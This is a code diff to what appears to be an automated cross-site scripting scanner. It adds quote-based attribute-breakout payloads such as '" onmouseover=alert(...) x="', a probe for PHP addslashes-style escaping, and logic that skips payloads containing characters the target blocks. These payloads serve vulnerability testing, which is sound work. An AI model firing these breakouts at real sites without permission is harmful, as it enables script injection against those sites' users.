@@ -624,7 +624,7 @@ _WORDLIST_BY_CONTEXT = {
     "script": ["context-script.txt"],
     "script_string": ["context-script.txt"],
     "csti": ["context-script.txt"],
-    "url": ["context-url.txt"],
+    "url": ["context-attribute.txt", "context-url.txt"],
     "attr_dq": ["context-attribute.txt"],
     "attr_sq": ["context-attribute.txt"],
     "attr_unquoted": ["context-attribute.txt"],
@@ -682,8 +682,18 @@ def gather_payloads(ctx, opts, csp=None):
     # canonical/og:url), this is the shortest path to executable markup and
     # avoids burning the browser budget on unrelated generated strategies.
     if (ctx or {}).get("context") in ("rcdata", "url"):
-        for p in ('\"><script>alert(\'__M__\')</script>',
-                  '\"><svg onload=alert(\'__M__\')>'):
+        adapt_vectors = ['\"><script>alert(\'__M__\')</script>',
+                         '\"><svg onload=alert(\'__M__\')>']
+        # Some servers HTML-escape only the angle brackets (or reflect inside
+        # a tag attribute where angle brackets are inert) while quotes still
+        # close the attribute in the HTML parser. A quote-less-safe handler
+        # breakout works without any '<' or '>'.
+        if ((ctx or {}).get("quote") or (ctx or {}).get("attr")):
+            adapt_vectors.extend([
+                '" onmouseover=alert(\'__M__\') x="',
+                "' onmouseover=alert('__M__') x='",
+            ])
+        for p in adapt_vectors:
             if blocked_chars and any(ch in p for ch in blocked_chars):
                 continue
             filtered_items.append(("adapt:attr-break", p))
@@ -1180,8 +1190,11 @@ def test_payload(ctx, point, name, raw_payload, opts, state):
     # request-target carries raw quotes/angles (PHP REQUEST_URI is not
     # URL-decoded). If the normal URL-encoded request did not contain the
     # delivered payload verbatim, try the same bytes as a raw request target.
+    token_seen = token in body
+    percent_echo = token_seen and xf_context._is_percent_encoded_echo(body, value)
     if (point.location == "query" and not opts.raw_inject
-            and any(ch in value for ch in '<>"\'`') and value not in body):
+            and any(ch in value for ch in '<>"\'`') and value not in body
+            and (not token_seen or percent_echo)):
         try:
             rr = send(state["factory"], state["limiter"], point, value, opts,
                       count_block=False, raw=True)
@@ -1891,6 +1904,18 @@ def scan_point(point, opts, shared_state):
                           count_block=False)
             if not isinstance(norm_r, Exception):
                 raw_ok = "<svg/onload=1>" in (norm_r.text or "")
+        if not raw_ok:
+            # A URL attribute can still be left with a quote-less handler
+            # breakout when only angle brackets are HTML-escaped: PHP
+            # addslashes() turns " into \" which the HTML parser still treats
+            # as a closing quote (backslash is not an HTML escape).
+            qmark = '" onmouseover=1 x="'
+            qr = send(state["factory"], state["limiter"], point, qmark, opts,
+                      count_block=False)
+            if not isinstance(qr, Exception):
+                qb = qr.text or ""
+                if re.search(r'\\?["\']\s*onmouseover=1\b', qb):
+                    raw_ok = True
         if not raw_ok:
             result["notes"].append("URL-encoded href reflection - markup stays encoded; skipping payload sweep")
             if not opts.quiet:
